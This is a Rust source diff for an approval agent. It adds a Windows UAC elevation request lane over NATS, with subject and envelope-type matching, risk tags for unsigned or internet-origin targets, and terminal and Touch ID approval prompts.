@@ -23,11 +23,12 @@ use clap::ValueEnum;
 use clap::{CommandFactory as _, Parser, Subcommand};
 use futures::StreamExt as _;
 use oshioki_agent::approval_view::{
-    execution_details, format_editor, invocation_label, invoking_user_label, quote_argv,
-    runas_label,
+    execution_details, format_editor, invocation_label, invoking_user_label,
+    is_uac_shell_or_interpreter, quote_argv, runas_label, uac_application_label,
+    uac_effective_signature, uac_origin_label, uac_publisher_label, windows_path_basename,
 };
 use oshioki_agent::{
-    Identity, LoadedSettings, OpenedRequest, SignerKind, VerifiedSettingsBytes,
+    Identity, LoadedSettings, OpenedRequest, OpenedUacRequest, SignerKind, VerifiedSettingsBytes,
     ledger::{
         ClaimedRequest, Ledger, LocalOutcome, PendingReceipt, ReceiptOutcome, Recorder, Transport,
     },
@@ -37,8 +38,10 @@ use oshioki_agent::{
 use oshioki_protocol::v1::request_digest;
 use oshioki_protocol::{
     ALLOW_PLAINTEXT_NATS_ENV, AUTH_ENVELOPE_TYPE, ActivationV1, AliveV1, AuthDecisionV1,
-    AuthEnvelopeV1, AuthRequestV1, DecisionV1, DeviceKindV1, OpenedAuthRequestV1,
-    RequestEnvelopeV1, allow_plaintext_nats, check_nats_url, escape_for_terminal, nats_url_is_tls,
+    AuthEnvelopeV1, AuthRequestV1, DecisionV1, DeviceKindV1, ObservedUacTargetV1,
+    OpenedAuthRequestV1, RequestEnvelopeV1, UAC_ENVELOPE_TYPE, UacDecisionV1, UacEnvelopeV1,
+    UacRequestKindV1, UacRequestV1, UacSignatureStatusV1, UacTrustStateV1, allow_plaintext_nats,
+    check_nats_url, escape_for_terminal, nats_url_is_tls,
 };
 use sha2::{Digest as _, Sha256};
 use tokio::io::{AsyncReadExt as _, AsyncWriteExt as _};
@@ -94,6 +97,7 @@ struct RequestAdmission {
 enum RequestOutcome {
     Command(Box<DecisionV1>),
     Authentication(Box<AuthDecisionV1>),
+    WindowsUac(Box<UacDecisionV1>),
     /// The lane finished with nothing to deliver: the prompt was skipped,
     /// dismissed, or the deadline passed while it was up. There is no answer
     /// to relay, and the claim still counts as answered, so a replay raises
@@ -232,6 +236,7 @@ impl RequestAdmission {
     // acknowledgement window. Waiting consumes no socket or network permit.
     fn defer_network(
         &self,
+        subject: &str,
         payload: &[u8],
         identity: &Arc<Identity>,
         decider: &Arc<Decider>,
@@ -249,6 +254,7 @@ impl RequestAdmission {
             retry_slots: None,
             ..self.clone()
         };
+        let subject = subject.to_owned();
         let payload = payload.to_vec();
         let identity = Arc::clone(identity);
         let decider = Arc::clone(decider);
@@ -257,7 +263,7 @@ impl RequestAdmission {
             let _slot = slot;
             tokio::time::sleep_until(started + NETWORK_RETRY_DELAY).await;
             if started.elapsed() < Duration::from_secs(1) {
-                dispatch_nats_request(&payload, &identity, &decider, nats, &retry);
+                dispatch_nats_request(&subject, &payload, &identity, &decider, nats, &retry);
             }
         });
     }
@@ -1019,6 +1025,7 @@ async fn cmd_run(
             } => message.context("request stream closed")?,
         };
         dispatch_nats_request(
+            message.subject.as_str(),
             &message.payload,
             &identity,
             &decider,
@@ -1064,19 +1071,25 @@ fn start_ledger_socket(
     });
 }
 
-/// The merged inbound subscription: command approval and contextual sudo
-/// authentication arrive on separate subject trees and are dispatched by
-/// envelope type, not by the subject they came in on. The authentication
-/// half is absent on a device that may never answer one.
-type Lane = futures::stream::Select<async_nats::Subscriber, AuthLane>;
+/// The merged inbound subscription: command approval, contextual sudo
+/// authentication, and Windows UAC elevation arrive on separate subject trees.
+/// Hardware-only lanes are absent on a device that may never answer them.
+type Lane = futures::stream::SelectAll<async_nats::Subscriber>;
 
-/// The authentication half of [`Lane`]: one subscription, or none at all on
-/// a device that may never answer an authentication.
-type AuthLane =
-    futures::stream::Flatten<futures::stream::Iter<std::option::IntoIter<async_nats::Subscriber>>>;
-
-fn lane(requests: async_nats::Subscriber, authentications: Option<async_nats::Subscriber>) -> Lane {
-    futures::stream::select(requests, futures::stream::iter(authentications).flatten())
+fn lane(
+    requests: async_nats::Subscriber,
+    authentications: Option<async_nats::Subscriber>,
+    uac: Option<async_nats::Subscriber>,
+) -> Lane {
+    let mut all = futures::stream::SelectAll::new();
+    all.push(requests);
+    if let Some(sub) = authentications {
+        all.push(sub);
+    }
+    if let Some(sub) = uac {
+        all.push(sub);
+    }
+    all
 }
 
 /// Reads only the envelope's `type` tag, so one delivery can be routed to a
@@ -1090,10 +1103,10 @@ struct EnvelopeTypeV1 {
     message_type: Option<String>,
 }
 
-/// Routes one delivery to its lane. Anything carrying a `type` this agent
-/// does not implement is logged and dropped: answering an envelope whose
-/// meaning is unknown is exactly what must not happen.
+/// Routes one delivery to its lane after verifying the NATS subject matches
+/// the envelope type tag (preventing cross-lane smuggling).
 fn dispatch_nats_request(
+    subject: &str,
     payload: &[u8],
     identity: &Arc<Identity>,
     decider: &Arc<Decider>,
@@ -1103,21 +1116,8 @@ fn dispatch_nats_request(
     if payload.len() > oshioki_protocol::v1::MAX_ENVELOPE_BYTES {
         return;
     }
-    match serde_json::from_slice::<EnvelopeTypeV1>(payload) {
-        Ok(EnvelopeTypeV1 { message_type: None }) => {}
-        Ok(EnvelopeTypeV1 {
-            message_type: Some(message_type),
-        }) => {
-            if message_type == AUTH_ENVELOPE_TYPE {
-                dispatch_nats_authentication(payload, identity, decider, nats, admission);
-            } else {
-                warn!(
-                    envelope_type = %escape_for_terminal(&message_type),
-                    "ignoring envelope of an unknown type"
-                );
-            }
-            return;
-        }
+    let envelope_type = match serde_json::from_slice::<EnvelopeTypeV1>(payload) {
+        Ok(parsed) => parsed.message_type,
         Err(error) => {
             warn!(
                 error = %escape_for_terminal(&error.to_string()),
@@ -1125,13 +1125,31 @@ fn dispatch_nats_request(
             );
             return;
         }
+    };
+    match (subject, envelope_type.as_deref()) {
+        (s, None) if s.starts_with("oshioki.request.") => {
+            dispatch_nats_command(subject, payload, identity, decider, nats, admission);
+        }
+        (s, Some(t)) if s.starts_with("oshioki.auth.") && t == AUTH_ENVELOPE_TYPE => {
+            dispatch_nats_authentication(subject, payload, identity, decider, nats, admission);
+        }
+        (s, Some(t)) if s.starts_with("oshioki.uac.") && t == UAC_ENVELOPE_TYPE => {
+            dispatch_nats_uac(subject, payload, identity, decider, nats, admission);
+        }
+        _ => {
+            warn!(
+                subject = %escape_for_terminal(subject),
+                envelope_type = %escape_for_terminal(envelope_type.as_deref().unwrap_or("<none>")),
+                "ignoring envelope whose type does not match its NATS subject lane"
+            );
+        }
     }
-    dispatch_nats_command(payload, identity, decider, nats, admission);
 }
 
 /// Decodes and admits one NATS delivery. Admission happens before opening the
 /// sealed body, so a deferred delivery does no crypto work until admitted.
 fn dispatch_nats_command(
+    subject: &str,
     payload: &[u8],
     identity: &Arc<Identity>,
     decider: &Arc<Decider>,
@@ -1149,7 +1167,7 @@ fn dispatch_nats_command(
         }
     };
     let Some((permit, slot)) = admission.reserve_network(&envelope.host) else {
-        admission.defer_network(payload, identity, decider, nats);
+        admission.defer_network(subject, payload, identity, decider, nats);
         return;
     };
     let opened = match identity.open_request(&envelope) {
@@ -1268,7 +1286,9 @@ async fn resolve_command_claim(
                             // authentication answer can never surface here;
                             // relaying nothing is the only safe reading of one
                             // that did.
-                            RequestOutcome::Authentication(_) | RequestOutcome::Unanswered => None,
+                            RequestOutcome::Authentication(_)
+                            | RequestOutcome::WindowsUac(_)
+                            | RequestOutcome::Unanswered => None,
                         });
                     }
                     Relay::Expired => return Ok(None),
@@ -1639,6 +1659,7 @@ fn notify_auto_denied(command: &str, host: &str, filter_name: &str, view_id: u64
 /// publish — a skipped prompt publishes nothing and the host falls back to
 /// asking for a password.
 fn dispatch_nats_authentication(
+    subject: &str,
     payload: &[u8],
     identity: &Arc<Identity>,
     decider: &Arc<Decider>,
@@ -1662,7 +1683,7 @@ fn dispatch_nats_authentication(
         return;
     }
     let Some((permit, slot)) = admission.reserve_network(&envelope.host) else {
-        admission.defer_network(payload, identity, decider, nats);
+        admission.defer_network(subject, payload, identity, decider, nats);
         return;
     };
     let opened = match identity.open_auth_request(&envelope) {
@@ -1794,7 +1815,9 @@ async fn resolve_authentication_claim_with_state(
                             RequestOutcome::Authentication(decision) => {
                                 Some(decision.as_ref().clone())
                             }
-                            RequestOutcome::Command(_) | RequestOutcome::Unanswered => None,
+                            RequestOutcome::Command(_)
+                            | RequestOutcome::WindowsUac(_)
+                            | RequestOutcome::Unanswered => None,
                         });
                     }
                     Relay::Expired => return Ok(None),
@@ -2062,6 +2085,406 @@ async fn publish_authentication(
     Ok(())
 }
 
+/// Decodes and admits one Windows UAC elevation delivery over NATS.
+fn dispatch_nats_uac(
+    subject: &str,
+    payload: &[u8],
+    identity: &Arc<Identity>,
+    decider: &Arc<Decider>,
+    nats: Option<async_nats::Client>,
+    admission: &RequestAdmission,
+) {
+    let envelope: UacEnvelopeV1 = match serde_json::from_slice(payload) {
+        Ok(envelope) => envelope,
+        Err(error) => {
+            warn!(
+                error = %escape_for_terminal(&error.to_string()),
+                "ignoring malformed Windows UAC request"
+            );
+            return;
+        }
+    };
+    if !identity_may_uac(identity, &envelope.request_id) {
+        return;
+    }
+    let Some((permit, slot)) = admission.reserve_network(&envelope.host) else {
+        admission.defer_network(subject, payload, identity, decider, nats);
+        return;
+    };
+    let opened = match identity.open_uac_request(&envelope) {
+        Ok(Some(opened)) => opened,
+        Ok(None) => return,
+        Err(error) => {
+            warn!(
+                request_id = %escape_for_terminal(&envelope.request_id),
+                error = %escape_for_terminal(&error.to_string()),
+                "ignoring Windows UAC request"
+            );
+            return;
+        }
+    };
+    let payload_hash = payload_hash(&opened.raw);
+    let claim = permit.claim(&uac_dedupe_key(&envelope.request_id), payload_hash);
+    if matches!(claim, Claim::Duplicate) {
+        warn!(
+            request_id = %escape_for_terminal(&envelope.request_id),
+            "discarding duplicate Windows UAC request"
+        );
+        return;
+    }
+    let identity = Arc::clone(identity);
+    let decider = Arc::clone(decider);
+    let recorder = admission.recorder.clone();
+    tokio::spawn(async move {
+        let _slot = slot;
+        let mut receipt = recorder.follow(
+            ClaimedRequest::WindowsUac(&opened),
+            payload_hash,
+            Transport::Nats,
+            matches!(claim, Claim::Owner(_)),
+        );
+        if let Some(nats) = &nats
+            && let Err(error) = publish_alive(nats, &opened.request.request_id).await
+        {
+            warn!(
+                request_id = %escape_for_terminal(&opened.request.request_id),
+                error = %escape_for_terminal(&error.to_string()),
+                "native liveness acknowledgement failed; Windows UAC prompt suppressed"
+            );
+            return;
+        }
+        let verdict = resolve_uac_claim(
+            claim,
+            &identity,
+            &decider,
+            &opened,
+            payload_hash,
+            &mut receipt,
+        )
+        .await;
+        let result = match verdict {
+            Ok(Some(decision)) => match nats {
+                Some(nats) => {
+                    let published = publish_uac(&nats, &opened.request, decision).await;
+                    receipt.delivered(published.is_ok());
+                    published
+                }
+                None => Ok(()),
+            },
+            Ok(None) => Ok(()),
+            Err(error) => Err(error),
+        };
+        if let Err(error) = result {
+            warn!(
+                request_id = %escape_for_terminal(&opened.request.request_id),
+                error = %escape_for_terminal(&error.to_string()),
+                "Windows UAC decision failed"
+            );
+        }
+    });
+}
+
+async fn resolve_uac_claim(
+    claim: Claim,
+    identity: &Arc<Identity>,
+    decider: &Decider,
+    opened: &OpenedUacRequest,
+    payload_hash: [u8; 32],
+    receipt: &mut PendingReceipt<'_>,
+) -> Result<Option<UacDecisionV1>> {
+    let mut claim = claim;
+    let mut lease = loop {
+        match claim {
+            Claim::Duplicate => return Ok(None),
+            Claim::Owner(lease) => break lease,
+            Claim::Attach(mut waiter) => {
+                claim = match waiter.wait(opened.request.expires_at).await {
+                    Relay::Answer(outcome) => {
+                        return Ok(match outcome.as_ref() {
+                            RequestOutcome::WindowsUac(decision) => Some(decision.as_ref().clone()),
+                            RequestOutcome::Command(_)
+                            | RequestOutcome::Authentication(_)
+                            | RequestOutcome::Unanswered => None,
+                        });
+                    }
+                    Relay::Expired => return Ok(None),
+                    Relay::Abandoned => {
+                        waiter.reclaim(&uac_dedupe_key(&opened.request.request_id), payload_hash)
+                    }
+                };
+            }
+        }
+    };
+    receipt.owns_claim();
+    if opened.request.expires_at <= now() {
+        receipt.ended(ReceiptOutcome::Expired);
+    }
+    let local = match lease.readiness(opened.request.expires_at).await {
+        ApprovalReady::Unreviewed => LocalOutcome::Unreviewed,
+        ApprovalReady::Expired => LocalOutcome::Expired,
+        ApprovalReady::Prompt => {
+            decide_uac(identity, decider, opened, lease.approval.as_ref()).await?
+        }
+    };
+    let outcome = (&local).into();
+    let decision = local.into_signed();
+    lease.answered(match &decision {
+        Some(decision) => RequestOutcome::WindowsUac(Box::new(decision.clone())),
+        None => RequestOutcome::Unanswered,
+    });
+    receipt.ended(outcome);
+    Ok(decision)
+}
+
+/// Dedupe key for one Windows UAC request, namespaced away from command and
+/// authentication lanes so IDs minted independently can never collide.
+fn uac_dedupe_key(request_id: &str) -> String {
+    format!("uac:{request_id}")
+}
+
+fn identity_may_uac(identity: &Identity, request_id: &str) -> bool {
+    if identity.device_kind() == DeviceKindV1::SecureEnclave {
+        return true;
+    }
+    warn!(
+        request_id = %escape_for_terminal(request_id),
+        "ignoring Windows UAC request: this device holds a software key, which cannot \
+         answer a Windows UAC elevation"
+    );
+    false
+}
+
+async fn decide_uac(
+    identity: &Arc<Identity>,
+    decider: &Decider,
+    opened: &OpenedUacRequest,
+    #[cfg_attr(not(target_os = "macos"), allow(unused_variables))] approval: Option<
+        &PendingApproval,
+    >,
+) -> Result<LocalOutcome<UacDecisionV1>> {
+    let request = &opened.request;
+    if request.expires_at <= now() {
+        bail!("Windows UAC request already expired");
+    }
+    match decider {
+        #[cfg(target_os = "macos")]
+        Decider::TouchId(prompt) => mac::decide_uac(prompt, identity, opened, approval).await,
+        Decider::Auto(_) => {
+            warn!(
+                request_id = %escape_for_terminal(&request.request_id),
+                "ignoring Windows UAC request: --auto never answers a Windows UAC elevation"
+            );
+            Ok(LocalOutcome::Failed)
+        }
+        Decider::Prompt(prompter) => {
+            let summary = format!(
+                "{}  #{}\n",
+                uac_summary(request),
+                request_digest(&opened.raw)
+            );
+            match prompter
+                .ask_uac(&request.request_id, &summary, request.expires_at)
+                .await?
+            {
+                UacAnswer::Approve => Ok(LocalOutcome::Signed(
+                    identity.approve_uac(opened, &uac_reason_for_raw(request, &opened.raw))?,
+                )),
+                UacAnswer::Deny => Ok(LocalOutcome::Signed(identity.build_uac_deny(opened)?)),
+                UacAnswer::Skipped => Ok(LocalOutcome::Dismissed),
+                UacAnswer::Expired => Ok(LocalOutcome::Expired),
+            }
+        }
+    }
+}
+
+fn uac_summary(request: &UacRequestV1) -> String {
+    let trusted = &request.trusted;
+    let requester = trusted.requesting_user.as_deref().map_or_else(
+        || format!("Session {}", trusted.session_id),
+        escape_for_terminal,
+    );
+    let app = escape_for_terminal(&uac_application_label(&request.observed));
+    let publisher = escape_for_terminal(&uac_publisher_label(&request.observed));
+    let origin = uac_origin_label(&request.observed);
+    let desktop = if trusted.secure_desktop {
+        "Secure desktop"
+    } else {
+        "Standard desktop"
+    };
+    format!(
+        "Approve Windows UAC on {}\n  requested by: {requester}\n  elevates as: {} (Administrator)\n  application: {app}\n  publisher: {publisher}\n  origin: {origin}\n  prompt: {desktop}\n",
+        escape_for_terminal(&trusted.host),
+        escape_for_terminal(&trusted.target_admin_account),
+    )
+}
+
+fn uac_reason_target(observed: &ObservedUacTargetV1) -> String {
+    let ObservedUacTargetV1::Available(target) = observed else {
+        return "unknown target".to_owned();
+    };
+    match &target.request_kind {
+        UacRequestKindV1::Exe {
+            application_name, ..
+        } => {
+            let exe = windows_path_basename(application_name);
+            if let Some(pkg) = &target.msi_package {
+                format!("{exe} ({})", windows_path_basename(&pkg.path))
+            } else {
+                exe.to_owned()
+            }
+        }
+        UacRequestKindV1::Msi {
+            path,
+            package_name,
+            product_name,
+            ..
+        } => target
+            .msi_package
+            .as_ref()
+            .map(|b| windows_path_basename(&b.path))
+            .or_else(|| path.as_deref().map(windows_path_basename))
+            .or(package_name.as_deref().filter(|s| !s.is_empty()))
+            .or(product_name.as_deref().filter(|s| !s.is_empty()))
+            .unwrap_or("unknown target")
+            .to_owned(),
+        UacRequestKindV1::Com {
+            clsid,
+            friendly_name,
+            ..
+        } => match friendly_name.as_deref().filter(|s| !s.is_empty()) {
+            Some(name) => format!("{name} ({clsid})"),
+            None => clsid.clone(),
+        },
+        UacRequestKindV1::ActiveX {
+            local_install_source,
+        } => local_install_source
+            .as_deref()
+            .map(windows_path_basename)
+            .or_else(|| {
+                target
+                    .binary
+                    .as_ref()
+                    .map(|b| windows_path_basename(&b.path))
+            })
+            .unwrap_or("ActiveX control")
+            .to_owned(),
+        UacRequestKindV1::PackagedApp {
+            application_name,
+            package_family_name,
+            ..
+        } => application_name
+            .as_deref()
+            .filter(|s| !s.is_empty())
+            .map(windows_path_basename)
+            .or_else(|| {
+                target
+                    .binary
+                    .as_ref()
+                    .map(|b| windows_path_basename(&b.path))
+            })
+            .or(package_family_name.as_deref().filter(|s| !s.is_empty()))
+            .unwrap_or("unknown target")
+            .to_owned(),
+    }
+}
+
+fn uac_reason_risk_tags(observed: &ObservedUacTargetV1) -> Vec<&'static str> {
+    let ObservedUacTargetV1::Available(target) = observed else {
+        return vec!["[TARGET UNAVAILABLE]"];
+    };
+    let mut tags = Vec::new();
+    if is_uac_shell_or_interpreter(target) {
+        tags.push("[SHELL]");
+    }
+    match uac_effective_signature(target) {
+        UacSignatureStatusV1::Unsigned => tags.push("[UNSIGNED]"),
+        UacSignatureStatusV1::Invalid { .. } => tags.push("[INVALID SIGNATURE]"),
+        UacSignatureStatusV1::Unavailable => tags.push("[UNVERIFIED]"),
+        UacSignatureStatusV1::Verified { .. } => {
+            if target.msi_package.is_some()
+                && let Some(binary) = &target.binary
+            {
+                match &binary.signature {
+                    UacSignatureStatusV1::Unsigned => tags.push("[UNSIGNED]"),
+                    UacSignatureStatusV1::Invalid { .. } => tags.push("[INVALID SIGNATURE]"),
+                    UacSignatureStatusV1::Verified { .. } | UacSignatureStatusV1::Unavailable => {}
+                }
+            }
+        }
+    }
+    let is_internet = target
+        .binary
+        .as_ref()
+        .and_then(|b| b.zone_id)
+        .is_some_and(|z| z >= 3)
+        || target
+            .msi_package
+            .as_ref()
+            .and_then(|b| b.zone_id)
+            .is_some_and(|z| z >= 3);
+    if is_internet {
+        tags.push("[INTERNET]");
+    }
+    if target.trust_state != UacTrustStateV1::Trusted {
+        tags.push("[UNTRUSTED]");
+    }
+    tags
+}
+
+fn uac_reason_for_raw(request: &UacRequestV1, raw: &[u8]) -> String {
+    let trusted = &request.trusted;
+    let short = |value: &str, limit| truncate_chars(&escape_for_terminal(value), limit);
+    let head = format!(
+        "approve UAC on {} as {}",
+        short(&trusted.host, 16),
+        short(&trusted.target_admin_account, 18),
+    );
+    let tags = uac_reason_risk_tags(&request.observed);
+    let target_limit = if tags.is_empty() { 38 } else { 24 };
+    let target = short(&uac_reason_target(&request.observed), target_limit);
+    let publisher = short(&uac_publisher_label(&request.observed), 20);
+    let body = if tags.is_empty() {
+        format!("{target} ({publisher})")
+    } else {
+        format!("{} {target} ({publisher})", tags.join(" "))
+    };
+    sheet_reason(&head, &body, None, true, raw)
+}
+
+fn is_uac_subscription_acl_error(message: &str) -> bool {
+    message.contains("oshioki.uac.")
+        && (message.contains("Permissions Violation")
+            || message.contains("Authorization Violation"))
+}
+
+async fn publish_uac(
+    nats: &async_nats::Client,
+    request: &UacRequestV1,
+    decision: UacDecisionV1,
+) -> Result<()> {
+    nats.publish(
+        format!("oshioki.verdict.{}", request.request_id),
+        serde_json::to_vec(&decision)?.into(),
+    )
+    .await
+    .context("publish Windows UAC decision")?;
+    nats.flush().await?;
+    let verb = match decision {
+        UacDecisionV1::ApproveNative(_) => "approved",
+        UacDecisionV1::ApproveWebauthn(_) => {
+            unreachable!("agent never builds WebAuthn UAC approvals")
+        }
+        UacDecisionV1::Deny(_) => "denied",
+    };
+    info!(
+        request_id = %escape_for_terminal(&request.request_id),
+        host = %escape_for_terminal(&request.trusted.host),
+        verb,
+        "Windows UAC decision published"
+    );
+    Ok(())
+}
+
 /// Connect NATS and subscribe to requests, or return `None` when the network
 /// is unset so the agent answers socket requests only. An unreachable NATS
 /// is not an error: the client keeps connecting in the background and the
@@ -2085,7 +2508,21 @@ async fn subscribe_requests(identity: &Identity) -> Result<Option<(async_nats::C
                     warn!("NATS disconnected; reconnecting in the background");
                 }
                 async_nats::Event::ServerError(error) => {
-                    warn!(error = %escape_for_terminal(&error.to_string()), "NATS server error");
+                    let rendered = escape_for_terminal(&error.to_string());
+                    // NATS delivers SUB ACL rejections asynchronously as server
+                    // errors without tearing down unrelated subscriptions. Do
+                    // not emit the raw broker error string (which contains
+                    // "Permissions Violation") so scripts/oshioki-laptop-setup's
+                    // agent.log grep does not falsely abort when connecting to
+                    // an older external broker whose ACL does not yet include
+                    // `oshioki.uac.>`.
+                    if is_uac_subscription_acl_error(&rendered) {
+                        warn!(
+                            "broker ACL does not yet include oshioki.uac.>; Windows UAC requests will not arrive until the agent subscribe ACL is widened (sudo requests and authentications remain active)"
+                        );
+                    } else {
+                        warn!(error = %rendered, "NATS server error");
+                    }
                 }
                 async_nats::Event::ClientError(error) => {
                     warn!(error = %escape_for_terminal(&error.to_string()), "NATS connect failed; retrying");
@@ -2111,21 +2548,32 @@ async fn subscribe_requests(identity: &Identity) -> Result<Option<(async_nats::C
     // its refusal regardless — the hook connects to this agent by name
     // there, and silence would look like a transport fault rather than the
     // answer it is.
-    let authentications = if identity.device_kind() == DeviceKindV1::SecureEnclave {
-        Some(
-            nats.subscribe("oshioki.auth.>")
-                .await
-                .context("subscribe authentications")?,
+    let (authentications, uac) = if identity.device_kind() == DeviceKindV1::SecureEnclave {
+        (
+            Some(
+                nats.subscribe("oshioki.auth.>")
+                    .await
+                    .context("subscribe authentications")?,
+            ),
+            Some(
+                nats.subscribe("oshioki.uac.>")
+                    .await
+                    .context(
+                        "subscribe Windows UAC requests on oshioki.uac.> (verify the agent NATS user's subscribe ACL includes oshioki.uac.>)",
+                    )?,
+            ),
         )
     } else {
-        info!("this device holds a software key; not subscribing to sudo authentications");
-        None
+        info!(
+            "this device holds a software key; not subscribing to sudo authentications or Windows UAC requests"
+        );
+        (None, None)
     };
     info!(
         fingerprint = %identity.fingerprint(),
         "NATS connection in progress; requests are answered once it is up"
     );
-    Ok(Some((nats, lane(requests, authentications))))
+    Ok(Some((nats, lane(requests, authentications, uac))))
 }
 
 /// Answer one opened request. Anything but a signed outcome means no verdict
@@ -2911,6 +3359,15 @@ enum AuthenticationAnswer {
     Expired,
 }
 
+/// What the terminal said to one Windows UAC elevation request.
+#[derive(Debug, PartialEq, Eq)]
+enum UacAnswer {
+    Approve,
+    Deny,
+    Skipped,
+    Expired,
+}
+
 /// The terminal prompt, serialized across concurrent requests.
 ///
 /// Stdin is read by one long-lived task feeding a channel. A reader started
@@ -3011,6 +3468,39 @@ impl Prompter {
             }
         }
     }
+
+    /// Asks the terminal about one Windows UAC elevation request.
+    /// `y` approves, `n` emits an explicit ECDH-MAC denial, and anything else
+    /// skips without denying so another enrolled device can still answer.
+    async fn ask_uac(&self, request_id: &str, summary: &str, expires_at: i64) -> Result<UacAnswer> {
+        let mut lines = self.lines.lock().await;
+        let Some(remaining) = remaining_until(expires_at) else {
+            return Ok(UacAnswer::Expired);
+        };
+        while lines.try_recv().is_ok() {}
+        print!(
+            "{}",
+            uac_prompt_output(request_id, summary, io::stdout().is_terminal())
+        );
+        io::stdout().flush()?;
+        match tokio::time::timeout(remaining, lines.recv()).await {
+            Ok(Some(answer)) => {
+                let trimmed = answer.trim();
+                if trimmed.eq_ignore_ascii_case("y") || trimmed.eq_ignore_ascii_case("yes") {
+                    Ok(UacAnswer::Approve)
+                } else if trimmed.eq_ignore_ascii_case("n") || trimmed.eq_ignore_ascii_case("no") {
+                    Ok(UacAnswer::Deny)
+                } else {
+                    Ok(UacAnswer::Skipped)
+                }
+            }
+            Ok(None) => bail!("stdin closed"),
+            Err(_) => {
+                println!("\nWindows UAC request expired before it was answered");
+                Ok(UacAnswer::Expired)
+            }
+        }
+    }
 }
 
 /// What one terminal prompt may print. Stdout backs the persistent agent log
@@ -3047,6 +3537,18 @@ fn authentication_prompt_output(
             "authentication request {} needs an answer, but stdout is not a terminal: \
              no request details are shown here\n[Enter to authenticate, anything else / \
              timeout to skip] ",
+            escape_for_terminal(request_id)
+        )
+    }
+}
+
+fn uac_prompt_output(request_id: &str, summary: &str, stdout_is_terminal: bool) -> String {
+    if stdout_is_terminal {
+        format!("{summary}[y to approve, n to deny, Enter/other to skip] ")
+    } else {
+        format!(
+            "Windows UAC request {} needs an answer, but stdout is not a terminal: \
+             no request details are shown here\n[y to approve, n to deny, Enter/other to skip] ",
             escape_for_terminal(request_id)
         )
     }
@@ -3112,16 +3614,20 @@ mod mac {
 
     use anyhow::Result;
     use oshioki_agent::{
-        Identity, MacApproval, OpenedRequest,
+        Identity, MacApproval, OpenedRequest, OpenedUacRequest,
         approval_view::ApprovalView,
         ledger::LocalOutcome,
         touchid::{AttemptError, Outcome, PromptCancel, ScreenLock, TouchIdPrompt},
     };
     use oshioki_enclave::SignError;
-    use oshioki_protocol::{AuthDecisionV1, DecisionV1, OpenedAuthRequestV1, escape_for_terminal};
+    use oshioki_protocol::{
+        AuthDecisionV1, DecisionV1, OpenedAuthRequestV1, UacDecisionV1, escape_for_terminal,
+    };
     use tracing::{error, info};
 
-    use super::{PendingApproval, approval_reason_for_raw, authentication_reason_for_raw};
+    use super::{
+        PendingApproval, approval_reason_for_raw, authentication_reason_for_raw, uac_reason_for_raw,
+    };
 
     /// The login session's lock state, read fresh each time it is asked for.
     pub struct Screen;
@@ -3334,7 +3840,12 @@ mod mac {
             // Dismissal carries no signature, and an unsigned denial is
             // indistinguishable from a forgery: the hook fails closed at
             // the deadline instead.
-            Ok(Outcome::Approved(_) | Outcome::Denied | Outcome::Unreviewed) => {}
+            Ok(
+                Outcome::Approved(_)
+                | Outcome::Denied
+                | Outcome::ExplicitlyDenied
+                | Outcome::Unreviewed,
+            ) => {}
             Ok(Outcome::Expired) => {
                 info!(
                     request_id = %escape_for_terminal(&request.request_id),
@@ -3413,7 +3924,12 @@ mod mac {
             .ask_gated(&request.request_id, expires_at, approval, sign)
             .await;
         match &result {
-            Ok(Outcome::Approved(_) | Outcome::Denied | Outcome::Unreviewed) => {}
+            Ok(
+                Outcome::Approved(_)
+                | Outcome::Denied
+                | Outcome::ExplicitlyDenied
+                | Outcome::Unreviewed,
+            ) => {}
             Ok(Outcome::Expired) => {
                 info!(
                     request_id = %escape_for_terminal(&request.request_id),
@@ -3430,6 +3946,63 @@ mod mac {
             }
         }
         Ok(LocalOutcome::from_prompt(result))
+    }
+
+    /// Asks for one Windows UAC elevation approval. Only an explicit Deny
+    /// button click emits an ECDH-MAC `UacDecisionV1::Deny` (without Touch ID);
+    /// Escape, Touch ID sheet cancellation, or expiry publishes nothing so
+    /// another enrolled device (such as a phone) can still answer.
+    pub async fn decide_uac(
+        prompt: &TouchIdPrompt,
+        identity: &Arc<Identity>,
+        opened: &OpenedUacRequest,
+        approval: Option<&PendingApproval>,
+    ) -> Result<LocalOutcome<UacDecisionV1>> {
+        let request = &opened.request;
+        let reason = uac_reason_for_raw(request, &opened.raw);
+        let expires_at = request.expires_at;
+        let sign = {
+            let (identity, opened) = (Arc::clone(identity), opened.clone());
+            move |attempt| {
+                let prompt = MacApproval {
+                    view: ApprovalView::windows_uac(&opened.request),
+                    sheet_reason: &reason,
+                    expires_at,
+                    attempt,
+                    on_open_origin: None,
+                    on_session_ready: None,
+                };
+                identity.approve_uac_mac(&opened, prompt).map_err(classify)
+            }
+        };
+        let result = prompt
+            .ask_gated(&request.request_id, expires_at, approval, sign)
+            .await;
+        match result {
+            Ok(Outcome::Approved(decision)) => Ok(LocalOutcome::Signed(decision)),
+            Ok(Outcome::ExplicitlyDenied) => {
+                let denial = identity.build_uac_deny(opened)?;
+                Ok(LocalOutcome::Signed(denial))
+            }
+            Ok(Outcome::Denied) => Ok(LocalOutcome::Dismissed),
+            Ok(Outcome::Unreviewed) => Ok(LocalOutcome::Unreviewed),
+            Ok(Outcome::Expired) => {
+                info!(
+                    request_id = %escape_for_terminal(&request.request_id),
+                    host = %escape_for_terminal(&request.trusted.host),
+                    "Windows UAC request expired unanswered"
+                );
+                Ok(LocalOutcome::Expired)
+            }
+            Err(error) => {
+                error!(
+                    request_id = %escape_for_terminal(&request.request_id),
+                    error = %escape_for_terminal(&format!("{error:#}")),
+                    "native Windows UAC approval failed"
+                );
+                Ok(LocalOutcome::Failed)
+            }
+        }
     }
 
     fn resolve_opener_action(
@@ -3488,10 +4061,12 @@ mod mac {
         Some((label, callback))
     }
 
-    /// Distinguish dismissal and expiry from a presentation or signing error.
+    /// Distinguish dismissal, explicit deny, and expiry from a presentation or
+    /// signing error.
     fn classify(error: anyhow::Error) -> AttemptError {
         match error.downcast_ref::<SignError>() {
             Some(SignError::Canceled) => AttemptError::Canceled,
+            Some(SignError::ExplicitlyDenied) => AttemptError::ExplicitlyDenied,
             Some(SignError::Expired) => AttemptError::Expired,
             _ => AttemptError::Failed(error),
         }
@@ -3951,7 +4526,14 @@ mod tests {
             .map(|_| admission.reserve_network(&request.host).unwrap())
             .collect();
         let payload = sealed_envelope_bytes(&identity, &request);
-        dispatch_nats_request(&payload, &identity, &decider, None, &admission);
+        dispatch_nats_request(
+            &format!("oshioki.request.{}", request.request_id),
+            &payload,
+            &identity,
+            &decider,
+            None,
+            &admission,
+        );
         assert!(admission.request_ids.lock().unwrap().is_empty());
         drop(held);
         // Wait for the queued delivery to finish admission, independent of
